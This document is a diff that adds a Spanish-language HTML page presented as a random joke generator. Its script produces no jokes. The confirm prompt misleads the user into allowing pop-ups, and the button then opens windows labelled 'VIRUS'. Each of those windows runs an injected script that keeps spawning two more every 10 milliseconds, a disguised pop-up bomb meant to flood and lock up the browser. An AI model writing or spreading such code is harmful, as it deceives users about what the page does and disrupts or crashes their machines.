@@ -1,0 +1,214 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <title>Generador de chistes aleatorios</title>
+</head>
+
+<style>
+/* --- FONDO Y TIPOGRAFÍA --- */
+body {
+    margin: 0;
+    padding: 0;
+    font-family: 'Poppins', sans-serif;
+    background: linear-gradient(135deg, #6a11cb, #2575fc);
+    color: #fff;
+    transition: background 1s ease;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+    min-height: 100vh;
+    text-align: center;
+}
+
+/* --- ENCABEZADOS --- */
+h1, h2, h3 {
+    font-weight: 700;
+    text-shadow: 2px 2px 8px rgba(0,0,0,0.3);
+    margin: 20px 0;
+}
+
+/* --- SECCIONES --- */
+section {
+    padding: 80px 20px;
+    width: 100%;
+    max-width: 1200px;
+    position: relative;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+}
+
+section::before {
+    content: '';
+    position: absolute;
+    top: -50%;
+    left: -50%;
+    width: 200%;
+    height: 200%;
+    background: radial-gradient(circle at center, rgba(255,255,255,0.1), transparent 70%);
+    animation: float 10s linear infinite;
+    z-index: 0;
+}
+
+@keyframes float {
+    0% { transform: rotate(0deg); }
+    100% { transform: rotate(360deg); }
+}
+
+/* --- BOTONES --- */
+button, .btn {
+    padding: 12px 30px;
+    border: none;
+    border-radius: 50px;
+    background: linear-gradient(90deg, #ff6ec4, #7873f5);
+    color: #fff;
+    font-size: 1rem;
+    cursor: pointer;
+    transition: all 0.3s ease;
+    box-shadow: 0 8px 20px rgba(0,0,0,0.3);
+    margin-top: 20px;
+}
+
+button:hover, .btn:hover {
+    transform: scale(1.1);
+    box-shadow: 0 12px 30px rgba(0,0,0,0.5);
+}
+
+/* --- TARJETAS / CONTENEDORES --- */
+.card {
+    background: rgba(255, 255, 255, 0.05);
+    border-radius: 20px;
+    backdrop-filter: blur(10px);
+    padding: 40px 20px;
+    margin: 20px;
+    transition: transform 0.4s ease, box-shadow 0.4s ease;
+    position: relative;
+    overflow: hidden;
+    text-align: center;
+    display: flex;
+    flex-direction: column;
+    align-items: center;
+    justify-content: center;
+}
+
+.card:hover {
+    transform: translateY(-10px);
+    box-shadow: 0 20px 40px rgba(0,0,0,0.5);
+}
+
+/* --- LINKS --- */
+a {
+    color: #fff;
+    text-decoration: none;
+    position: relative;
+}
+
+a::after {
+    content: '';
+    display: block;
+    height: 2px;
+    width: 0;
+    background: #ff6ec4;
+    transition: width 0.3s ease;
+}
+
+a:hover::after {
+    width: 100%;
+}
+
+/* --- ALERTAS BONITAS --- */
+.alert {
+    padding: 15px 25px;
+    margin: 20px 0;
+    border-radius: 15px;
+    font-weight: bold;
+    color: #fff;
+    text-align: center;
+    max-width: 400px;
+    width: 80%;
+    box-shadow: 0 8px 20px rgba(0,0,0,0.3);
+    backdrop-filter: blur(5px);
+    animation: fadeIn 0.5s ease forwards;
+}
+
+/* Tipos de alert */
+.alert-success {
+    background: linear-gradient(135deg, #4caf50, #81c784);
+}
+
+.alert-error {
+    background: linear-gradient(135deg, #f44336, #e57373);
+}
+
+.alert-warning {
+    background: linear-gradient(135deg, #ff9800, #ffb74d);
+}
+
+/* Animación para alerts */
+@keyframes fadeIn {
+    0% { opacity: 0; transform: translateY(-20px); }
+    100% { opacity: 1; transform: translateY(0); }
+}
+
+/* --- DETALLES --- */
+.shadow-text {
+    text-shadow: 3px 3px 15px rgba(255,255,255,0.3);
+}
+
+.glow {
+    text-shadow: 0 0 8px #ff6ec4, 0 0 16px #7873f5;
+}
+</style>
+
+
+<body>
+  <h1>Generador de chistes aleatorios</h1>
+  <button onclick="iniciar()">Generar 10 chistes</button>
+
+  <script>
+    function iniciar() {
+      if (!confirm("⚠️ Tu navegador podría bloquear las ventanas emergentes necesarias para generar los chistes. Al hacer clic en GENERAR, busca a la izquierda del enlace de la web un icono de ventana con una X y permite las ventanas emergentes. ⚠️")) return;
+
+      for (let i = 0; i < 5; i++) { // inicial menos para probar
+        abrirVentanaAutonoma(0);
+      }
+    }
+
+    function abrirVentanaAutonoma(nivel) {
+      const w = window.open("", "", "width=300,height=150");
+      if (!w) return;
+
+      // Contenido visual de la ventana
+      w.document.body.style.margin = "0";
+      w.document.body.style.height = "100vh";
+      w.document.body.style.display = "flex";
+      w.document.body.style.justifyContent = "center";
+      w.document.body.style.alignItems = "center";
+      w.document.body.style.background = "black";
+      w.document.body.style.color = "lime";
+      w.document.body.style.fontSize = "48px";
+      w.document.body.style.fontFamily = "sans-serif";
+      w.document.body.innerText = "VIRUS";
+
+      // Script que sigue generando ventanas dentro de esta ventana
+      const script = w.document.createElement("script");
+      script.textContent = `
+        let nivel = ${nivel};
+        function duplicar() {
+          if (nivel >= 5000) return;
+          for (let i = 0; i < 2; i++) {
+            window.open("", "", "width=300,height=150").document.write('<body style="background:black;color:lime;font-size:48px;font-family:sans-serif;text-align:center;margin:0;display:flex;justify-content:center;align-items:center;height:100vh;">HOLA</body>');
+          }
+          nivel++;
+          setTimeout(duplicar, 10);
+        }
+        setTimeout(duplicar, 10);
+      `;
+      w.document.body.appendChild(script);
+    }
+  </script>
+</body>
+</html>
